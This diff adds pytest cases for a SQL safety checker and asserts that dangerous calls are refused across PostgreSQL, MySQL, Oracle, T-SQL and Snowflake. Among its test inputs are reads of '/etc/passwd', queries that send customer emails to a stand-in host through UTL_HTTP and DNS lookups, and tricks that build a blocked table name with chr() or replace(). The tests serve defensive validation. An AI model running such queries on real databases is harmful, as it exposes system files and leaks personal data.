@@ -750,3 +750,292 @@ def test_harmless_neighbours_of_new_denials_pass() -> None:
     assert check_sql("SELECT json_serialize_sql('SELECT 1')").ok
     assert check_sql("SELECT sniff_csv, st_read FROM t").ok
     assert check_sql("SELECT a AS parquet_schema FROM t").ok
+
+
+# --- wave 2: cross-dialect function inventory (S1.1-S1.7, S1.9, S1.10) ---
+
+_NQ_BACKUP = [ObjectRef(None, "shop", "orders_backup_2019")]
+
+
+def _refused(sql: str, name: str) -> None:
+    v = check_sql(sql, never_query=_NQ_BACKUP)
+    assert not v.ok, sql
+    assert any(name in r for r in v.reasons), v.reasons
+
+
+@pytest.mark.parametrize(
+    ("sql", "name"),
+    [
+        pytest.param("SELECT LOAD_FILE('/etc/passwd')", "load_file", id="S1.1-load_file"),
+        pytest.param("SELECT `load_file`('/etc/passwd')", "load_file", id="S1.1-backtick"),
+        pytest.param("SELECT mysql.load_file('/etc/passwd')", "load_file", id="S1.1-qualified"),
+        pytest.param("SELECT pg_ls_dir('.')", "pg_ls_dir", id="S1.2-pg_ls_dir"),
+        pytest.param("SELECT pg_catalog.pg_ls_dir('/')", "pg_ls_dir", id="S1.2-qualified"),
+        pytest.param("SELECT pg_ls_waldir()", "pg_ls_waldir", id="S1.2-pg_ls_family"),
+        pytest.param(
+            "SELECT * FROM pg_stat_file('postgresql.conf')", "pg_stat_file", id="S1.2-stat"
+        ),
+        pytest.param("SELECT * FROM pg_logdir_ls()", "pg_logdir_ls", id="S1.2-logdir_ls"),
+        pytest.param("SELECT lo_get(16400)", "lo_get", id="S1.2-lo_get"),
+        pytest.param("SELECT loread(LO_OPEN(16400, 262144), 9)", "lo_open", id="S1.2-lo_open"),
+        pytest.param('SELECT "lo_get"(16400)', "lo_get", id="S1.2-quoted"),
+    ],
+)
+def test_s1_file_readers_refused(sql: str, name: str) -> None:
+    _refused(sql, name)
+
+
+@pytest.mark.parametrize(
+    ("sql", "name"),
+    [
+        pytest.param(
+            "SELECT dbms_xmlgen.getxmltype('SELECT * FROM shop.orders') FROM dual",
+            "dbms_xmlgen",
+            id="S1.3-getxmltype",
+        ),
+        pytest.param(
+            "SELECT dbms_xmlgen.getxml('SELECT * FROM shop.' || chr(111) || "
+            "'rders_backup_2019') FROM dual",
+            "dbms_xmlgen",
+            id="S1.3-chr-build",
+        ),
+        pytest.param(
+            "SELECT DBMS_XMLGEN.GETXMLTYPE(replace('SELECT * FROM shop.oXrders_backup_2019',"
+            "'X','')) FROM dual",
+            "dbms_xmlgen",
+            id="S1.3-replace-build",
+        ),
+        pytest.param("SELECT sys.dbms_xmlgen.getxml('q') FROM dual", "dbms_xmlgen", id="S1.3-sys"),
+        pytest.param("SELECT \"DBMS_XMLGEN\".getxml('q') FROM dual", "dbms_xmlgen", id="S1.3-q"),
+        pytest.param("SELECT `dbms_xmlgen.getxml`('q') FROM dual", "dbms_xmlgen", id="S1.3-bt"),
+        pytest.param("SELECT dbms_xmlquery.getxml('q') FROM dual", "dbms_xmlquery", id="S1.3-xq"),
+        pytest.param(
+            "SELECT UTL_HTTP.request('http://x.example/' || email) FROM shop.customers",
+            "utl_http",
+            id="S1.4-utl_http",
+        ),
+        pytest.param(
+            "SELECT utl_inaddr.get_host_address(email || '.x.example') FROM shop.customers",
+            "utl_inaddr",
+            id="S1.4-utl_inaddr",
+        ),
+        pytest.param("SELECT \"UTL_HTTP\".request('u') FROM dual", "utl_http", id="S1.4-quoted"),
+        pytest.param("SELECT sys.utl_http.request('u') FROM dual", "utl_http", id="S1.4-sys"),
+        pytest.param(
+            "SELECT httpuritype('http://x.example/').getclob() FROM dual",
+            "httpuritype",
+            id="S1.4-httpuritype",
+        ),
+        pytest.param(
+            "SELECT httpuritype.createuri('http://x.example/').getclob() FROM dual",
+            "httpuritype",
+            id="S1.4-httpuritype-qualifier",
+        ),
+        pytest.param("SELECT uritype('u') FROM dual", "uritype", id="S1.4-uritype"),
+        pytest.param(
+            "SELECT dburitype('/SHOP/ORDERS').getclob() FROM dual", "dburitype", id="S1.4-db"
+        ),
+    ],
+)
+def test_s1_oracle_packages_refused(sql: str, name: str) -> None:
+    _refused(sql, name)
+
+
+@pytest.mark.parametrize(
+    ("sql", "name"),
+    [
+        pytest.param(
+            "SELECT * FROM sys.fn_xe_file_target_read_file('C:\\x\\*.xel', NULL, NULL, NULL)",
+            "fn_xe_file_target_read_file",
+            id="S1.5-xe",
+        ),
+        pytest.param(
+            "SELECT * FROM fn_get_audit_file('C:\\a\\*.sqlaudit', DEFAULT, DEFAULT)",
+            "fn_get_audit_file",
+            id="S1.5-audit",
+        ),
+        pytest.param(
+            "SELECT * FROM sys.dm_os_file_exists('C:\\boot.ini')",
+            "dm_os_file_exists",
+            id="S1.5-exists",
+        ),
+    ],
+)
+def test_s1_tsql_file_readers_refused(sql: str, name: str) -> None:
+    _refused(sql, name)
+
+
+@pytest.mark.parametrize(
+    ("sql", "name"),
+    [
+        pytest.param("SELECT $1 FROM @stage/file.csv", "stage", id="S1.6-stage"),
+        pytest.param("SELECT $1 FROM @~/f.csv", "stage", id="S1.6-user-stage"),
+        pytest.param("SELECT $1 FROM @%orders", "stage", id="S1.6-table-stage"),
+        pytest.param("SELECT t.$1 FROM @mydb.s.st/x.csv t", "stage", id="S1.6-qualified"),
+        pytest.param("SELECT * FROM shop.orders, @st/f.csv", "stage", id="S1.6-comma"),
+        pytest.param(
+            "SELECT * FROM shop.orders o JOIN @st/f.csv f ON o.id = f.$1", "stage", id="S1.6-join"
+        ),
+        pytest.param("SELECT * FROM (@st)", "stage", id="S1.6-paren"),
+        pytest.param("SELECT * FROM @orders_tvp", "stage", id="S1.6-tsql-table-variable"),
+        pytest.param(
+            "SELECT * FROM TABLE(INFER_SCHEMA(LOCATION=>'@stage', FILE_FORMAT=>'ff'))",
+            "infer_schema",
+            id="S1.6-infer_schema",
+        ),
+        pytest.param(
+            "SELECT SYSTEM$GET_PRIVATELINK_CONFIG()",
+            "system$get_privatelink_config",
+            id="S1.6-sys$",
+        ),
+        pytest.param('SELECT "SYSTEM$WHITELIST"()', "system$whitelist", id="S1.6-sys$-quoted"),
+    ],
+)
+def test_s1_snowflake_stages_refused(sql: str, name: str) -> None:
+    _refused(sql, name)
+
+
+@pytest.mark.parametrize(
+    "name",
+    [
+        "nextval",
+        "NEXTVAL",
+        "setval",
+        "set_config",
+        "pg_catalog.set_config",
+        "pg_terminate_backend",
+        "pg_cancel_backend",
+        "pg_advisory_lock",
+        "pg_advisory_xact_lock_shared",
+        "pg_try_advisory_lock",
+        "pg_reload_conf",
+        "pg_rotate_logfile",
+    ],
+)
+def test_s1_7_state_changers_refused(name: str) -> None:
+    v = check_sql(f"SELECT {name}('x')")
+    last = name.rsplit(".", 1)[-1].casefold()
+    assert not v.ok
+    assert f"SG801: {last}() changes server state" in v.reasons, v.reasons
+
+
+@pytest.mark.parametrize(
+    ("sql", "name"),
+    [
+        pytest.param(
+            "SELECT * FROM [sys].[fn_get_audit_file]('x', DEFAULT, DEFAULT)",
+            "fn_get_audit_file",
+            id="S1.9-audit",
+        ),
+        pytest.param(
+            "SELECT * FROM sys.[dm_os_file_exists]('C:\\boot.ini')",
+            "dm_os_file_exists",
+            id="S1.9-dm",
+        ),
+        pytest.param("SELECT * FROM [dbo].[read_csv]('x')", "read_csv", id="S1.9-read_family"),
+        pytest.param("SELECT * FROM [query]('SELECT 1')", "query", id="S1.9-query"),
+        pytest.param("SELECT [openquery](srv, 'SELECT 1')", "openquery", id="S1.9-openquery"),
+        pytest.param("SELECT [utl_http].[request]('u')", "utl_http", id="S1.9-qualifier"),
+        pytest.param("SELECT [nextval]('s')", "nextval", id="S1.9-state"),
+    ],
+)
+def test_s1_9_bracket_calls_refused(sql: str, name: str) -> None:
+    _refused(sql, name)
+
+
+@pytest.mark.parametrize(
+    ("sql", "name"),
+    [
+        pytest.param("SELECT * FROM DIRECTORY(@stage)", "directory", id="sf-directory"),
+        pytest.param(
+            "SELECT GET_PRESIGNED_URL(@st, 'f.csv')", "get_presigned_url", id="sf-presign"
+        ),
+        pytest.param(
+            "SELECT build_scoped_file_url(@st, 'f')", "build_scoped_file_url", id="sf-scoped"
+        ),
+        pytest.param(
+            "SELECT build_stage_file_url(@st, 'f')", "build_stage_file_url", id="sf-stage"
+        ),
+        pytest.param("SELECT build_any_file_url(@st, 'f')", "build_any_file_url", id="sf-family"),
+        pytest.param("SELECT get_stage_location(@st)", "get_stage_location", id="sf-location"),
+        pytest.param("SELECT get_absolute_path(@st, 'f')", "get_absolute_path", id="sf-abs"),
+        pytest.param("SELECT get_relative_path(@st, 'f')", "get_relative_path", id="sf-rel"),
+        pytest.param("SELECT bfilename('DIR', 'f.txt') FROM dual", "bfilename", id="ora-bfilename"),
+        pytest.param("SELECT dbms_sql.open_cursor() FROM dual", "dbms_sql", id="ora-dbms_sql"),
+        pytest.param("SELECT dbms_ldap.init('h', 389) FROM dual", "dbms_ldap", id="ora-dbms_ldap"),
+        pytest.param(
+            "SELECT * FROM fn_trace_gettable('C:\\t.trc', DEFAULT)",
+            "fn_trace_gettable",
+            id="tsql-trace",
+        ),
+        pytest.param("SELECT pg_switch_wal()", "pg_switch_wal", id="pg-switch_wal"),
+        pytest.param(
+            "SELECT pg_create_restore_point('r')", "pg_create_restore_point", id="pg-restore"
+        ),
+        pytest.param("SELECT pg_stat_reset()", "pg_stat_reset", id="pg-stat_reset"),
+        pytest.param(
+            "SELECT pg_stat_reset_shared('io')", "pg_stat_reset_shared", id="pg-stat_reset-family"
+        ),
+        pytest.param("SELECT pg_notify('c', 'p')", "pg_notify", id="pg-notify"),
+        pytest.param(
+            "SELECT pg_create_physical_replication_slot('s')",
+            "pg_create_physical_replication_slot",
+            id="pg-phys-slot",
+        ),
+        pytest.param(
+            "SELECT pg_create_logical_replication_slot('s', 'p')",
+            "pg_create_logical_replication_slot",
+            id="pg-log-slot",
+        ),
+        pytest.param(
+            "SELECT pg_drop_replication_slot('s')", "pg_drop_replication_slot", id="pg-drop-slot"
+        ),
+        pytest.param(
+            "SELECT pg_replication_slot_advance('s', '0/0')",
+            "pg_replication_slot_advance",
+            id="pg-advance",
+        ),
+        pytest.param(
+            "SELECT * FROM pg_logical_slot_get_changes('s', NULL, NULL)",
+            "pg_logical_slot_get_changes",
+            id="pg-logical-slot",
+        ),
+    ],
+)
+def test_s1_10_inventory_extension_refused(sql: str, name: str) -> None:
+    _refused(sql, name)
+
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        # the same names as columns, aliases or plain qualifiers of a column
+        "SELECT load_file, utl_status, nextval, infer_schema, lo_get FROM shop.orders",
+        "SELECT o.nextval AS setval FROM shop.orders o",
+        "SELECT a.utl_status FROM shop.accounts a",
+        "SELECT utl_http, directory, bfilename FROM shop.accounts",
+        "SELECT utl_status FROM shop.accounts",
+        # functions that merely look alike
+        "SELECT json_value(payload, '$.a') FROM shop.events",
+        "SELECT ARRAY_AGG(id) FROM shop.orders",
+        "SELECT LOWER(email) FROM shop.customers",
+        "SELECT system FROM shop.sessions",
+        "SELECT dbms_random.value() FROM dual",
+        "SELECT dbms_lob.substr(note, 100, 1) FROM shop.orders",
+        # Oracle / Snowflake sequence pseudo-column: no call, accepted (documented limit)
+        "SELECT orders_seq.nextval FROM dual",
+        # '@' that is a bind parameter, not a stage
+        "SELECT * FROM shop.orders WHERE id = @id",
+        "SELECT * FROM shop.orders WHERE status IS DISTINCT FROM @s",
+        "SELECT EXTRACT(YEAR FROM @start) FROM shop.orders",
+        "SELECT TRIM(' ' FROM @s)",
+        "SELECT SUBSTRING(note FROM @p) FROM shop.orders",
+        "SELECT OVERLAY(note PLACING 'x' FROM @p) FROM shop.orders",
+        # bracketed names that are declared or plain identifiers, not called
+        "WITH [lo_get](a) AS (SELECT 1) SELECT * FROM [lo_get]",
+        "SELECT [read_csv] FROM [shop].[orders]",
+    ],
+)
+def test_s1_negative_controls_pass(sql: str) -> None:
+    v = check_sql(sql, never_query=_NQ_BACKUP)
+    assert v.ok, v.reasons
